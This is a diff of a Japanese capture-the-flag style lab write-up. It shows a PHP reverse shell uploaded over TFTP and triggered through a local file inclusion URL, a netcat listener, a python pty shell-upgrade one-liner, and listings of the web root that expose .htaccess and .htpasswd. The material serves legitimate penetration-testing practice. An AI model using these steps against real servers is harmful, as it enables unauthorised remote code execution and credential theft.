@@ -77,28 +77,31 @@ tftp> put php-reverse-shell.php
 ```
 
 Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる...はずがエラーとなった。
-```http://10.129.95.185/?file=/var/lib/tftpboot/shell.php```
+リバースシェルを取れた。
+```http://10.129.95.185/?file=/var/lib/tftpboot/php-reverse-shell.php```
 
+ターミナルを使いやすいしょうに、
+```text
+$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
 
+$ python3 -c'import pty;pty.spawn("/bin/bash")'
 
+www-data@included:/$ cd /var/www/
+cd /var/www/
+www-data@included:/var/www$ ls
+ls
+html
+www-data@included:/var/www$ cd html
+ls
+cd html
+www-data@included:/var/www/html$ ls
+default.css  fonts  fonts.css  home.php  images  index.php  license.txt
+www-data@included:/var/www/html$ ls -a
+ls -a
+.   .htaccess  default.css  fonts.css  images     license.txt
+..  .htpasswd  fonts        home.php   index.php
 
-
-
-
-
-
-
-
-
-
-
-
-
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
 
 
